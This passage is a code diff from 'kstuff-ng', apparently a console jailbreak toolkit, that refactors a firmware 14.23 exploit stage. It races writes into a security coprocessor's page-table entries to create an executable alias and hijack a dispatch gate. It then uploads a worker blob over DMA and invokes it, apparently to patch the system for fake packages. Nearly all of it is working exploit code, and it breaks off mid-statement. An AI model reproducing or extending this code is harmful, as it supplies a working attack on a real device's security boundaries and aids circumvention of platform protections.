@@ -15,6 +15,9 @@
 
 extern uint64_t sceKernelReadTsc(void);
 extern void kstuff_p3_log(const char* fmt, ...);
+#ifndef KSTUFF_SKIP_RACE_VERIFY
+#define KSTUFF_SKIP_RACE_VERIFY 0
+#endif
 extern const uint8_t fpkg_msgbuf_blob_common_start[];
 extern const uint8_t fpkg_msgbuf_blob_common_end[];
 extern const uint8_t fpkg_alias_blob_common_start[];
@@ -114,38 +117,274 @@ static int read_dispatch_window(const struct fpkg_msgbuf_address_profile *profil
 
 /* 14.23 alias-L2 bootstrap: the MP4 far-write aperture is closed on this
  * firmware, so the worker is uploaded into the DMA buffer and executed
- * through a race-rewritten L2 alias + GET_MMU dispatch gate. The worker
+ * through race-rewritten L2 aliases + GET_MMU dispatch gate. The worker
  * restores the full dispatch window from the plan snapshot. */
-#define ALIAS_1423_L2_TABLE_VA   0x102000ULL
-#define ALIAS_1423_L1_ENTRY_VA   0x100008ULL
-#define ALIAS_1423_DISPATCH_VA   0x11F1D0ULL
-#define ALIAS_1423_DISPATCH_LEN  0x290U
-#define ALIAS_1423_UXN_BIT       0x0040000000000000ULL
-#define ALIAS_1423_TEST_DESC     0x78000751ULL
-#define ALIAS_1423_EXEC_DESC     0x780007D1ULL
-#define ALIAS_1423_STOCK_TEST    0x79000741ULL
-#define ALIAS_1423_STOCK_EXEC    0x79200741ULL
-#define ALIAS_1423_TEST_VA       0x79000C00ULL
-#define ALIAS_1423_EXEC_VA       0x79200C00ULL
-#define ALIAS_1423_LANDING       0x19E000ULL
-#define ALIAS_1423_BLOB_OFF      0xC00U
-#define ALIAS_1423_BLOB_SIZE     0x3B8U
-#define ALIAS_1423_CONFIG_OFF    0x380U
-#define ALIAS_1423_RESP_OFF      0x4000U
-#define ALIAS_1423_T_TEST        0x88002E30ULL
-#define ALIAS_1423_T_EXEC        0x88002E38ULL
+#define ALIAS_1423_L2_TABLE_VA    0x102000ULL
+#define ALIAS_1423_L1_ENTRY_VA    0x100008ULL
+#define ALIAS_1423_DISPATCH_VA    0x11F1D0ULL
+#define ALIAS_1423_DISPATCH_LEN   0x290U
+#define ALIAS_1423_UXN_BIT        0x0040000000000000ULL
+#define ALIAS_1423_EXEC_DESC      0x780007D1ULL
+#define ALIAS_1423_STOCK_TEST     0x79000741ULL
+#define ALIAS_1423_STOCK_EXEC     0x79200741ULL
+#define ALIAS_1423_EXEC_VA        0x79200C00ULL
+#define ALIAS_1423_BLOB_OFF       0xC00U
+#define ALIAS_1423_BLOB_SIZE      0x3B8U
+#define ALIAS_1423_CONFIG_OFF     0x380U
+#define ALIAS_1423_T_EXEC         0x88002E38ULL
 /* L2[0x1CC] (VA 0x79800000) aliases PA 0x88000000 with AttrIdx4 Normal WB.
  * Writing the dispatch gate through this cacheable alias keeps the A53
  * data cache coherent with the low dispatch VA, even after a warm restart. */
-#define ALIAS_1423_L2_DISP_IDX   0x1CCU
-#define ALIAS_1423_L2_DISP_DESC  0x88000751ULL
-#define ALIAS_1423_T_L2_DISP     0x88002E50ULL
-#define ALIAS_1423_T_GATE        0x7981F2A0ULL
+#define ALIAS_1423_L2_DISP_IDX    0x1CCU
+#define ALIAS_1423_L2_DISP_DESC   0x88000751ULL
+#define ALIAS_1423_T_L2_DISP      0x88002E50ULL
+#define ALIAS_1423_GATE_VA        0x11F2A0ULL
+#define ALIAS_1423_T_GATE         0x7981F2A0ULL
+#define ALIAS_1423_READ_SPAN      0x1000ULL
 
-#define ALIAS_1423_PRE_BASE ALIAS_1423_L1_ENTRY_VA
-#define ALIAS_1423_PRE_END  (ALIAS_1423_DISPATCH_VA + ALIAS_1423_DISPATCH_LEN)
-#define ALIAS_1423_PRE_LEN  (ALIAS_1423_PRE_END - ALIAS_1423_PRE_BASE)
-#define ALIAS_1423_STOCK_MMU_HANDLER 0x111908ULL
+/* Pre-race stock window: copy up to 0x120000 (~128 KiB) instead of 0x19E000
+ * (~647 KiB). All L1/L2 checks and dispatch snapshot fit below 0x11F460. */
+enum {
+    ALIAS_1423_PRE_READ_BASE = (int)ALIAS_1423_L1_ENTRY_VA,
+    ALIAS_1423_PRE_READ_END = (int)(ALIAS_1423_DISPATCH_VA +
+                                    ALIAS_1423_DISPATCH_LEN),
+    ALIAS_1423_PRE_READ_LANDING = 0x120000,
+    ALIAS_1423_PRE_READ_SIZE = ALIAS_1423_PRE_READ_END -
+                               ALIAS_1423_PRE_READ_BASE,
+};
+
+_Static_assert(ALIAS_1423_PRE_READ_END > ALIAS_1423_PRE_READ_BASE &&
+               ALIAS_1423_PRE_READ_LANDING >= ALIAS_1423_PRE_READ_END,
+               "alias-1423 pre-race window bounds");
+_Static_assert(ALIAS_1423_PRE_READ_SIZE <= 0x20000,
+               "alias-1423 pre-race window unexpectedly large");
+_Static_assert(ALIAS_1423_L2_TABLE_VA + 0x1C0U * 8U >=
+                   ALIAS_1423_PRE_READ_BASE &&
+               ALIAS_1423_L2_TABLE_VA + 0x1C9U * 8U + 8U <=
+                   ALIAS_1423_PRE_READ_END,
+               "alias-1423 L2 checks must fit the merged window");
+_Static_assert(ALIAS_1423_DISPATCH_VA + ALIAS_1423_DISPATCH_LEN ==
+                   ALIAS_1423_PRE_READ_END,
+               "alias-1423 dispatch snapshot must end the merged window");
+
+static int alias_1423_read_and_check_stock(uint8_t *snapshot,
+                                           size_t snapshot_size) {
+    uint8_t *pre = malloc(ALIAS_1423_PRE_READ_SIZE);
+    if (!pre) {
+        klog_printf("kstuff-ng: fpkg: [!] alias-1423 pre-race window allocation failed\n");
+        return -1;
+    }
+    const int read_rc = a53_transport_alias_read_1423(
+        ALIAS_1423_PRE_READ_BASE, ALIAS_1423_PRE_READ_LANDING, pre,
+        ALIAS_1423_PRE_READ_SIZE);
+    if (read_rc != 0) {
+        free(pre);
+        klog_printf("kstuff-ng: fpkg: [!] alias-1423 stock pre-race read failed\n");
+        return -1;
+    }
+    uint64_t l1 = 0, buf_desc = 0, test_desc = 0, exec_desc = 0;
+    memcpy(&l1, pre + (size_t)(ALIAS_1423_L1_ENTRY_VA - ALIAS_1423_PRE_READ_BASE),
+           sizeof(l1));
+    memcpy(&buf_desc,
+           pre + (size_t)(ALIAS_1423_L2_TABLE_VA + 0x1C0U * 8U -
+                          ALIAS_1423_PRE_READ_BASE),
+           sizeof(buf_desc));
+    memcpy(&test_desc,
+           pre + (size_t)(ALIAS_1423_L2_TABLE_VA + 0x1C8U * 8U -
+                          ALIAS_1423_PRE_READ_BASE),
+           sizeof(test_desc));
+    memcpy(&exec_desc,
+           pre + (size_t)(ALIAS_1423_L2_TABLE_VA + 0x1C9U * 8U -
+                          ALIAS_1423_PRE_READ_BASE),
+           sizeof(exec_desc));
+    memcpy(snapshot,
+           pre + (size_t)(ALIAS_1423_DISPATCH_VA - ALIAS_1423_PRE_READ_BASE),
+           snapshot_size);
+    free(pre);
+
+    if ((l1 & 3ULL) != 3ULL ||
+        (l1 & 0x0000FFFFFFFFF000ULL) != 0x88002000ULL) {
+        klog_printf("kstuff-ng: fpkg: [!] alias-1423 L1[1] mismatch: 0x%llx\n",
+                    (unsigned long long)l1);
+        return -1;
+    }
+    if ((buf_desc & ~ALIAS_1423_UXN_BIT) != 0x78000741ULL ||
+        (test_desc & ~ALIAS_1423_UXN_BIT) != ALIAS_1423_STOCK_TEST ||
+        (exec_desc & ~ALIAS_1423_UXN_BIT) != ALIAS_1423_STOCK_EXEC) {
+        klog_printf("kstuff-ng: fpkg: [!] alias-1423 L2 table is not stock: "
+                    "buf=0x%llx test=0x%llx exec=0x%llx\n",
+                    (unsigned long long)buf_desc,
+                    (unsigned long long)test_desc,
+                    (unsigned long long)exec_desc);
+        return -1;
+    }
+    uint64_t type = 0, size = 0, handler = 0;
+    const size_t bb = 0x11F258U - (size_t)ALIAS_1423_DISPATCH_VA;
+    const size_t mm = 0x11F298U - (size_t)ALIAS_1423_DISPATCH_VA;
+    memcpy(&type, snapshot + bb + 8, 8);
+    memcpy(&size, snapshot + bb + 0x10, 8);
+    memcpy(&handler, snapshot + bb + 0x18, 8);
+    if (type != 0x01050030ULL || size != 0x28ULL || handler != 0x111698ULL) {
+        klog_printf("kstuff-ng: fpkg: [!] alias-1423 GET_BACKTRACE stock mismatch\n");
+        return -1;
+    }
+    memcpy(&type, snapshot + mm + 8, 8);
+    memcpy(&size, snapshot + mm + 0x10, 8);
+    memcpy(&handler, snapshot + mm + 0x18, 8);
+    if (type != 0x01200021ULL || size != 0x30ULL || handler != 0x111908ULL) {
+        klog_printf("kstuff-ng: fpkg: [!] alias-1423 GET_MMU stock mismatch\n");
+        return -1;
+    }
+    return 0;
+}
+
+static int alias_1423_upload_worker(
+        const struct fpkg_msgbuf_address_profile *profile, uint32_t plan_size) {
+    uint8_t blob[ALIAS_1423_BLOB_SIZE];
+    uint8_t verify[ALIAS_1423_BLOB_SIZE];
+    memcpy(blob, fpkg_alias_blob_common_start, sizeof(blob));
+    struct fpkg_bootstrap_worker_config cfg;
+    memset(&cfg, 0, sizeof(cfg));
+    cfg.request_bytes = plan_size;
+    cfg.restore_words = ALIAS_1423_DISPATCH_LEN / 8U;
+    cfg.response_va = profile->response_va;
+    cfg.restore_va = ALIAS_1423_DISPATCH_VA;
+    memcpy(blob + ALIAS_1423_CONFIG_OFF, &cfg, sizeof(cfg));
+    if (a53_transport_alias_dma_write_1423(ALIAS_1423_BLOB_OFF, blob,
+                                           sizeof(blob)) != 0 ||
+        a53_transport_alias_dma_read_1423(ALIAS_1423_BLOB_OFF, verify,
+                                          sizeof(verify)) != 0 ||
+        memcmp(verify, blob, sizeof(blob)) != 0) {
+        klog_printf("kstuff-ng: fpkg: [!] alias-1423 DMA worker upload failed\n");
+        return -1;
+    }
+    return 0;
+}
+
+/* Race L2[0x1C9] (exec alias) and L2[0x1CC] (cacheable dispatch alias),
+ * then verify both descriptors from one 4 KiB read before racing the gate. */
+static int alias_1423_install_aliases(void) {
+    enum {
+        PTE_WINDOW_BASE = (int)(ALIAS_1423_L2_TABLE_VA + 0x1C9U * 8U),
+        PTE_WINDOW_END = (int)(ALIAS_1423_L2_TABLE_VA +
+                               (ALIAS_1423_L2_DISP_IDX + 1U) * 8U),
+        PTE_WINDOW_SIZE = PTE_WINDOW_END - PTE_WINDOW_BASE,
+        PTE_EXEC_OFFSET = 0,
+        PTE_DISP_OFFSET = (int)(ALIAS_1423_L2_TABLE_VA +
+                                ALIAS_1423_L2_DISP_IDX * 8U) -
+                          PTE_WINDOW_BASE,
+    };
+    _Static_assert(PTE_WINDOW_SIZE == 0x20,
+                   "alias-1423 merged PTE window size");
+    _Static_assert(PTE_DISP_OFFSET + 8 <= PTE_WINDOW_SIZE,
+                   "alias-1423 merged PTE fields");
+
+#if KSTUFF_SKIP_RACE_VERIFY
+    if (a53_transport_alias_race_1423(ALIAS_1423_T_EXEC,
+                                      (uint32_t)ALIAS_1423_EXEC_DESC) != 0) {
+        klog_printf("kstuff-ng: fpkg: [!] alias-1423 exec alias race failed\n");
+        return -1;
+    }
+    if (a53_transport_alias_race_1423(ALIAS_1423_T_L2_DISP,
+                                      (uint32_t)ALIAS_1423_L2_DISP_DESC) != 0) {
+        klog_printf("kstuff-ng: fpkg: [!] alias-1423 dispatch alias race failed\n");
+        return -1;
+    }
+    klog_printf("kstuff-ng: fpkg: alias-1423 exec/dispatch races done (readback skipped)\n");
+    return 0;
+#else
+    uint8_t window[PTE_WINDOW_SIZE];
+    uint64_t merged_exec = 0, merged_disp = 0;
+    int exec_ok = 0, disp_ok = 0;
+    for (unsigned attempt = 1;
+         attempt <= 3 && !(exec_ok && disp_ok); attempt++) {
+        if (!exec_ok &&
+            a53_transport_alias_race_1423(ALIAS_1423_T_EXEC,
+                                          (uint32_t)ALIAS_1423_EXEC_DESC) != 0) {
+            klog_printf("kstuff-ng: fpkg: [!] alias-1423 exec alias race failed\n");
+            return -1;
+        }
+        if (!disp_ok &&
+            a53_transport_alias_race_1423(ALIAS_1423_T_L2_DISP,
+                                          (uint32_t)ALIAS_1423_L2_DISP_DESC) != 0) {
+            klog_printf("kstuff-ng: fpkg: [!] alias-1423 dispatch alias race failed\n");
+            return -1;
+        }
+        memset(window, 0, sizeof(window));
+        if (a53_transport_alias_read_1423(
+                (uint64_t)PTE_WINDOW_BASE,
+                (uint64_t)PTE_WINDOW_BASE + ALIAS_1423_READ_SPAN,
+                window, sizeof(window)) != 0)
+            break;
+        memcpy(&merged_exec, window + PTE_EXEC_OFFSET, sizeof(merged_exec));
+        memcpy(&merged_disp, window + PTE_DISP_OFFSET, sizeof(merged_disp));
+        exec_ok = merged_exec == ALIAS_1423_EXEC_DESC;
+        disp_ok = merged_disp == ALIAS_1423_L2_DISP_DESC;
+        if (!exec_ok)
+            klog_printf("kstuff-ng: fpkg: alias-1423 exec race retry %u merged readback 0x%llx\n",
+                        attempt, (unsigned long long)merged_exec);
+        if (!disp_ok)
+            klog_printf("kstuff-ng: fpkg: alias-1423 dispatch alias race retry %u merged readback 0x%llx\n",
+                        attempt, (unsigned long long)merged_disp);
+    }
+    if (!exec_ok) {
+        klog_printf("kstuff-ng: fpkg: [!] alias-1423 exec alias merged readback failed: 0x%llx\n",
+                    (unsigned long long)merged_exec);
+        return -1;
+    }
+    if (!disp_ok) {
+        klog_printf("kstuff-ng: fpkg: [!] alias-1423 dispatch alias merged PTE readback: 0x%llx\n",
+                    (unsigned long long)merged_disp);
+        return -1;
+    }
+    klog_printf("kstuff-ng: fpkg: alias-1423 merged exec/dispatch PTE readback ok\n");
+    return 0;
+#endif
+}
+
+static int alias_1423_install_gate(void) {
+#if KSTUFF_SKIP_RACE_VERIFY
+    if (a53_transport_alias_race_1423(ALIAS_1423_T_GATE,
+                                      (uint32_t)ALIAS_1423_EXEC_VA) != 0) {
+        klog_printf("kstuff-ng: fpkg: [!] alias-1423 dispatch gate race failed\n");
+        return -1;
+    }
+    klog_printf("kstuff-ng: fpkg: alias-1423 gate race done (readback skipped)\n");
+    return 0;
+#else
+    uint32_t gate[6] = {0};
+    for (unsigned attempt = 1; attempt <= 3; attempt++) {
+        if (a53_transport_alias_race_1423(ALIAS_1423_T_GATE,
+                                          (uint32_t)ALIAS_1423_EXEC_VA) != 0) {
+            klog_printf("kstuff-ng: fpkg: [!] alias-1423 dispatch gate race failed\n");
+            return -1;
+        }
+        /* The gate write now goes through the cacheable 0x79800000 alias,
+         * so the low-VA readback and the A53 dispatcher see the new entry
+         * without a cache eviction read. */
+        memset(gate, 0, sizeof(gate));
+        if (a53_transport_alias_read_1423(
+                ALIAS_1423_GATE_VA, ALIAS_1423_GATE_VA + ALIAS_1423_READ_SPAN,
+                gate, sizeof(gate)) != 0)
+            break;
+        if (gate[0] == 0x28U && gate[1] == 0x28U &&
+            gate[2] == 0x02050030U && gate[3] == 0U &&
+            gate[4] == (uint32_t)ALIAS_1423_EXEC_VA && gate[5] == 0U)
+            return 0;
+        klog_printf("kstuff-ng: fpkg: alias-1423 gate race retry %u readback: "
+                    "%x %x %x %x %x %x\n", attempt,
+                    gate[0], gate[1], gate[2], gate[3], gate[4], gate[5]);
+        if (!(gate[0] == 0x01200021U && gate[1] == 0U &&
+              gate[2] == 0x30U && gate[3] == 0U &&
+              gate[4] == 0x111908U && gate[5] == 0U))
+            break;
+    }
+    klog_printf("kstuff-ng: fpkg: [!] alias-1423 gate readback mismatch: "
+                "%x %x %x %x %x %x\n",
+                gate[0], gate[1], gate[2], gate[3], gate[4], gate[5]);
+    return -1;
+#endif
+}
 
 static int alias_install_1423(const struct fpkg_msgbuf_address_profile *profile,
                               const struct fpkg_bootstrap_record *records,
@@ -185,258 +424,48 @@ static int alias_install_1423(const struct fpkg_msgbuf_address_profile *profile,
                     invalid_index, (unsigned long)records[invalid_index].address);
         return FPKG_PATCH_FAILURE;
     }
-    uint64_t l1 = 0, buf_desc = 0, test_desc = 0, exec_desc = 0;
-    /* L1[1], the L2 entries we touch and the GET_MMU dispatch snapshot all
-     * live in one contiguous dev-text window: read them in a single A53
-     * roundtrip instead of five (~5.2 s saved). */
-    enum {
-        PRE_READ_BASE = (int)ALIAS_1423_L1_ENTRY_VA,
-        PRE_READ_END  = (int)(ALIAS_1423_DISPATCH_VA + ALIAS_1423_DISPATCH_LEN),
-        PRE_READ_LEN  = PRE_READ_END - PRE_READ_BASE,
-    };
-    uint8_t* pre = (uint8_t*)malloc(PRE_READ_LEN);
-    if (!pre) {
-        klog_printf("kstuff-ng: fpkg: [!] alias-1423 initial pre-read failed\n");
-        return FPKG_PATCH_FAILURE;
-    }
-    if (a53_transport_alias_read_1423((uint64_t)PRE_READ_BASE,
-                                      (uint64_t)PRE_READ_END, pre,
-                                      PRE_READ_LEN) != 0) {
-        free(pre);
-        klog_printf("kstuff-ng: fpkg: [!] alias-1423 initial pre-read failed\n");
-        return FPKG_PATCH_FAILURE;
-    }
-    memcpy(&l1, pre, sizeof(l1));
-    memcpy(&buf_desc, pre + (ALIAS_1423_L2_TABLE_VA + 0x1C0U * 8U - (uint64_t)PRE_READ_BASE), sizeof(buf_desc));
-    memcpy(&test_desc, pre + (ALIAS_1423_L2_TABLE_VA + 0x1C8U * 8U - (uint64_t)PRE_READ_BASE), sizeof(test_desc));
-    memcpy(&exec_desc, pre + (ALIAS_1423_L2_TABLE_VA + 0x1C9U * 8U - (uint64_t)PRE_READ_BASE), sizeof(exec_desc));
     uint8_t snapshot[ALIAS_1423_DISPATCH_LEN];
-    memcpy(snapshot, pre + (ALIAS_1423_DISPATCH_VA - (uint64_t)PRE_READ_BASE), sizeof(snapshot));
-    free(pre);
-    if ((l1 & 3ULL) != 3ULL ||
-        (l1 & 0x0000FFFFFFFFF000ULL) != 0x88002000ULL) {
-        klog_printf("kstuff-ng: fpkg: [!] alias-1423 L1[1] mismatch: 0x%llx\n",
-                    (unsigned long long)l1);
-        return FPKG_PATCH_FAILURE;
-    }
-    if ((buf_desc & ~ALIAS_1423_UXN_BIT) != 0x78000741ULL ||
-        (test_desc & ~ALIAS_1423_UXN_BIT) != ALIAS_1423_STOCK_TEST ||
-        (exec_desc & ~ALIAS_1423_UXN_BIT) != ALIAS_1423_STOCK_EXEC) {
-        klog_printf("kstuff-ng: fpkg: [!] alias-1423 L2 table is not stock: "
-                    "buf=0x%llx test=0x%llx exec=0x%llx\n",
-                    (unsigned long long)buf_desc,
-                    (unsigned long long)test_desc,
-                    (unsigned long long)exec_desc);
-        return FPKG_PATCH_FAILURE;
-    }
-    {
-        uint64_t type = 0, size = 0, handler = 0;
-        const size_t bb = 0x11F258U - (size_t)ALIAS_1423_DISPATCH_VA;
-        const size_t mm = 0x11F298U - (size_t)ALIAS_1423_DISPATCH_VA;
-        memcpy(&type, snapshot + bb + 8, 8);
-        memcpy(&size, snapshot + bb + 0x10, 8);
-        memcpy(&handler, snapshot + bb + 0x18, 8);
-        if (type != 0x01050030ULL || size != 0x28ULL ||
-            handler != 0x111698ULL) {
-            klog_printf("kstuff-ng: fpkg: [!] alias-1423 GET_BACKTRACE stock mismatch\n");
-            return FPKG_PATCH_FAILURE;
-        }
-        memcpy(&type, snapshot + mm + 8, 8);
-        memcpy(&size, snapshot + mm + 0x10, 8);
-        memcpy(&handler, snapshot + mm + 0x18, 8);
-        if (type != 0x01200021ULL || size != 0x30ULL ||
-            handler != ALIAS_1423_STOCK_MMU_HANDLER) {
-            klog_printf("kstuff-ng: fpkg: [!] alias-1423 GET_MMU stock mismatch\n");
-            return FPKG_PATCH_FAILURE;
-        }
-    }
-    uint8_t blob[ALIAS_1423_BLOB_SIZE];
-    uint8_t verify[ALIAS_1423_BLOB_SIZE];
-    memcpy(blob, fpkg_alias_blob_common_start, sizeof(blob));
-    {
-        struct fpkg_bootstrap_worker_config cfg;
-        memset(&cfg, 0, sizeof(cfg));
-        cfg.request_bytes = PLAN_SIZE;
-        cfg.restore_words = ALIAS_1423_DISPATCH_LEN / 8U;
-        cfg.response_va = profile->response_va;
-        cfg.restore_va = ALIAS_1423_DISPATCH_VA;
-        memcpy(blob + ALIAS_1423_CONFIG_OFF, &cfg, sizeof(cfg));
-    }
     kstuff_p3_log("kstuff-ng: DIAG ALIAS phase=preflight-start\n");
-    if (a53_transport_alias_dma_write_1423(ALIAS_1423_BLOB_OFF, blob,
-                                           sizeof(blob)) != 0 ||
-        a53_transport_alias_dma_read_1423(ALIAS_1423_BLOB_OFF, verify,
-                                          sizeof(verify)) != 0 ||
-        memcmp(verify, blob, sizeof(blob)) != 0) {
-        klog_printf("kstuff-ng: fpkg: [!] alias-1423 DMA worker upload failed\n");
+    if (alias_1423_read_and_check_stock(snapshot, sizeof(snapshot)) != 0 ||
+        alias_1423_upload_worker(profile, PLAN_SIZE) != 0)
         return FPKG_PATCH_FAILURE;
-    }
 
     /* From here on A53 page tables are mutated: any failure needs a reboot. */
+    klog_printf("kstuff-ng: fpkg: alias-1423 race R-X L2[0x1C9] -> 0x%llx and L2[0x1CC] -> 0x%llx\n",
+                (unsigned long long)ALIAS_1423_EXEC_DESC,
+                (unsigned long long)ALIAS_1423_L2_DISP_DESC);
     kstuff_p3_log("kstuff-ng: DIAG ALIAS phase=races-start\n");
-    klog_printf("kstuff-ng: fpkg: alias-1423 race exec L2[0x1C9], disp L2[0x1CC], test L2[0x1C8], gate\n");
-    {
-        /* Each race writes a 0x18-byte dispatch-style struct at its target:
-         *   target+0x00/0x04 = 0x28, target+0x08 = 0x02050030,
-         *   target+0x10 = command_no (the PTE word we want).
-         * Targets: test 0x88002E30 (PTE@E40), exec 0x88002E38 (PTE@E48),
-         * disp 0x88002E50 (PTE@E60). The exec struct covers E38..E4F, which
-         * includes E40 - so test MUST be raced after exec, otherwise exec
-         * overwrites the test PTE with 0x02050030.
-         * The gate race writes its 0x18-byte struct at 0x11F2A0, which lies
-         * inside the same dev-text window as the L2 entries. Race all four,
-         * then verify everything in ONE ~0x1C478-byte readback (the copy
-         * overhead is ~0.1 s vs ~1.05 s per separate round-trip). */
-        enum {
-            WIN_BASE = (int)(ALIAS_1423_L2_TABLE_VA + 0x1C8U * 8U),
-            GATE_OFF = (int)(0x11F2A0U - (uint32_t)WIN_BASE),
-            WIN_LEN  = (int)(0x11F2B8U - (uint32_t)WIN_BASE),
-        };
-#if KSTUFF_SKIP_RACE_VERIFY
-        if (a53_transport_alias_race_1423(ALIAS_1423_T_EXEC,
-                                          (uint32_t)ALIAS_1423_EXEC_DESC) != 0 ||
-            a53_transport_alias_race_1423(ALIAS_1423_T_L2_DISP,
-                                          (uint32_t)ALIAS_1423_L2_DISP_DESC) != 0 ||
-            a53_transport_alias_race_1423(ALIAS_1423_T_TEST,
-                                          (uint32_t)ALIAS_1423_TEST_DESC) != 0 ||
-            a53_transport_alias_race_1423(ALIAS_1423_T_GATE,
-                                          (uint32_t)ALIAS_1423_EXEC_VA) != 0) {
-            klog_printf("kstuff-ng: fpkg: [!] alias-1423 race sequence failed\n");
-            return FPKG_PATCH_REBOOT_REQUIRED;
-        }
-        kstuff_p3_log("kstuff-ng: DIAG ALIAS phase=races-done\n");
-        klog_printf("kstuff-ng: fpkg: alias-1423 races done (readback skipped)\n");
-#else
-        uint8_t* win = (uint8_t*)malloc((size_t)WIN_LEN);
-        if (!win) {
-            klog_printf("kstuff-ng: fpkg: [!] alias-1423 readback buffer allocation failed\n");
-            return FPKG_PATCH_REBOOT_REQUIRED;
-        }
-        uint64_t disp_desc = 0;
-        uint32_t gate[6] = {0};
-        int test_ok = 0, exec_ok = 0, disp_ok = 0, gate_ok = 0;
-        for (unsigned attempt = 1;
-             attempt <= 3 && !(test_ok && exec_ok && disp_ok && gate_ok); attempt++) {
-            if (!exec_ok) {
-                if (a53_transport_alias_race_1423(ALIAS_1423_T_EXEC,
-                                                  (uint32_t)ALIAS_1423_EXEC_DESC) != 0) {
-                    klog_printf("kstuff-ng: fpkg: [!] alias-1423 exec alias race failed\n");
-                    free(win);
-                    return FPKG_PATCH_REBOOT_REQUIRED;
-                }
-                /* exec's struct clobbers the test PTE at E40. */
-                test_ok = 0;
-            }
-            if (!disp_ok &&
-                a53_transport_alias_race_1423(ALIAS_1423_T_L2_DISP,
-                                              (uint32_t)ALIAS_1423_L2_DISP_DESC) != 0) {
-                klog_printf("kstuff-ng: fpkg: [!] alias-1423 dispatch alias race failed\n");
-                free(win);
-                return FPKG_PATCH_REBOOT_REQUIRED;
-            }
-            if (!test_ok &&
-                a53_transport_alias_race_1423(ALIAS_1423_T_TEST,
-                                              (uint32_t)ALIAS_1423_TEST_DESC) != 0) {
-                klog_printf("kstuff-ng: fpkg: [!] alias-1423 test race failed\n");
-                free(win);
-                return FPKG_PATCH_REBOOT_REQUIRED;
-            }
-            if (!gate_ok &&
-                a53_transport_alias_race_1423(ALIAS_1423_T_GATE,
-                                              (uint32_t)ALIAS_1423_EXEC_VA) != 0) {
-                klog_printf("kstuff-ng: fpkg: [!] alias-1423 dispatch gate race failed\n");
-                free(win);
-                return FPKG_PATCH_REBOOT_REQUIRED;
-            }
-            memset(win, 0, (size_t)WIN_LEN);
-            if (a53_transport_alias_read_1423((uint64_t)WIN_BASE,
-                                              (uint64_t)WIN_BASE + (uint64_t)WIN_LEN,
-                                              win, (size_t)WIN_LEN) != 0)
-                break;
-            memcpy(&test_desc, win + 0x00, sizeof(test_desc));
-            memcpy(&exec_desc, win + 0x08, sizeof(exec_desc));
-            memcpy(&disp_desc, win + 0x20, sizeof(disp_desc));
-            memcpy(gate, win + GATE_OFF, sizeof(gate));
-            test_ok = test_desc == ALIAS_1423_TEST_DESC;
-            exec_ok = exec_desc == ALIAS_1423_EXEC_DESC;
-            disp_ok = disp_desc == ALIAS_1423_L2_DISP_DESC;
-            gate_ok = gate[0] == 0x28U && gate[1] == 0x28U &&
-                      gate[2] == 0x02050030U && gate[3] == 0U &&
-                      gate[4] == (uint32_t)ALIAS_1423_EXEC_VA && gate[5] == 0U;
-            if (!test_ok)
-                klog_printf("kstuff-ng: fpkg: alias-1423 test race retry %u readback 0x%llx\n",
-                            attempt, (unsigned long long)test_desc);
-            if (!exec_ok)
-                klog_printf("kstuff-ng: fpkg: alias-1423 exec race retry %u readback 0x%llx\n",
-                            attempt, (unsigned long long)exec_desc);
-            if (!disp_ok)
-                klog_printf("kstuff-ng: fpkg: alias-1423 dispatch alias race retry %u readback 0x%llx\n",
-                            attempt, (unsigned long long)disp_desc);
-            if (!gate_ok) {
-                klog_printf("kstuff-ng: fpkg: alias-1423 gate race retry %u readback: "
-                            "%x %x %x %x %x %x\n", attempt,
-                            gate[0], gate[1], gate[2], gate[3], gate[4], gate[5]);
-                if (!(gate[0] == 0x01200021U && gate[1] == 0U &&
-                      gate[2] == 0x30U && gate[3] == 0U &&
-                      gate[4] == (uint32_t)ALIAS_1423_STOCK_MMU_HANDLER &&
-                      gate[5] == 0U))
-                    break;
-            }
-        }
-        free(win);
-        kstuff_p3_log("kstuff-ng: DIAG ALIAS phase=readback-done test_ok=%d exec_ok=%d disp_ok=%d gate_ok=%d\n", test_ok, exec_ok, disp_ok, gate_ok);
-        if (!test_ok) {
-            klog_printf("kstuff-ng: fpkg: [!] alias-1423 test PTE readback 0x%llx\n",
-                        (unsigned long long)test_desc);
-            return FPKG_PATCH_REBOOT_REQUIRED;
-        }
-        if (!exec_ok) {
-            klog_printf("kstuff-ng: fpkg: [!] alias-1423 exec alias race/readback failed: 0x%llx\n",
-                        (unsigned long long)exec_desc);
-            return FPKG_PATCH_REBOOT_REQUIRED;
-        }
-        if (!disp_ok) {
-            klog_printf("kstuff-ng: fpkg: [!] alias-1423 dispatch alias PTE readback 0x%llx\n",
-                        (unsigned long long)disp_desc);
-            return FPKG_PATCH_REBOOT_REQUIRED;
-        }
-        if (!gate_ok) {
-            klog_printf("kstuff-ng: fpkg: [!] alias-1423 gate readback mismatch: "
-                        "%x %x %x %x %x %x\n",
-                        gate[0], gate[1], gate[2], gate[3], gate[4], gate[5]);
-            return FPKG_PATCH_REBOOT_REQUIRED;
-        }
-#endif
+    if (alias_1423_install_aliases() != 0 ||
+        alias_1423_install_gate() != 0)
+        return FPKG_PATCH_REBOOT_REQUIRED;
+    kstuff_p3_log("kstuff-ng: DIAG ALIAS phase=readback-done\n");
+
+    const uint64_t nonce = sceKernelReadTsc() ^
+                           ((uint64_t)profile->firmware << 24) ^
+                           0x1423A5A55A5A1423ULL;
+    struct fpkg_bootstrap_worker_result reply;
+    klog_printf("kstuff-ng: fpkg: alias-1423 invoke worker via %x/%x\n",
+                (unsigned)ALIAS_1423_EXEC_VA, 0x28U);
+    kstuff_p3_log("kstuff-ng: DIAG ALIAS phase=invoke-start\n");
+    if (a53_transport_alias_invoke_worker_1423(
+            records, count, snapshot, sizeof(snapshot), nonce, &reply) != 0) {
+        klog_printf("kstuff-ng: fpkg: [!] alias-1423 worker invocation failed\n");
+        return FPKG_PATCH_REBOOT_REQUIRED;
     }
-    {
-        uint64_t nonce = sceKernelReadTsc() ^
-                         ((uint64_t)profile->firmware << 24) ^
-                         0x1423A5A55A5A1423ULL;
-        struct fpkg_bootstrap_worker_result reply;
-        kstuff_p3_log("kstuff-ng: DIAG ALIAS phase=invoke-start\n");
-        klog_printf("kstuff-ng: fpkg: alias-1423 invoke worker via %x/%x\n",
-                    (unsigned)ALIAS_1423_EXEC_VA, 0x28U);
-        if (a53_transport_alias_invoke_worker_1423(
-                records, count, snapshot, sizeof(snapshot), nonce,
-                &reply) != 0) {
-            klog_printf("kstuff-ng: fpkg: [!] alias-1423 worker invocation failed\n");
-            return FPKG_PATCH_REBOOT_REQUIRED;
-        }
-        kstuff_p3_log("kstuff-ng: DIAG ALIAS phase=worker-done\n");
-        klog_printf("kstuff-ng: fpkg: alias-1423 worker nonce=%llx marker=0x%08x "
